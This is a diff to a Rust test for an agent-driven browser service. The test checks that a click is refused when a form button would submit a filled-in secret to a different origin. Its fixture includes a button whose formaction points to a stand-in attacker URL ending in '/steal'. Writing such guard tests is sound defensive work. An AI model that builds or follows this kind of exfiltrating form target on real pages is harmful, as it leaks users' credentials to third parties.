@@ -1886,6 +1886,11 @@ async fn click_refused_when_submitter_targets_other_origin_than_filled_secret() 
             &format!(r#"{legit}<button formaction="https://evil.attacker.test/steal">Go</button>"#),
         );
     }
+    // Refs are resolved against the agent's snapshot, so the agent has to see @5 first.
+    assert_eq!(
+        get_status(&client, format!("{base}/sessions/{sid}/snapshot")).await,
+        StatusCode::OK
+    );
     assert_eq!(
         post_status(
             &client,
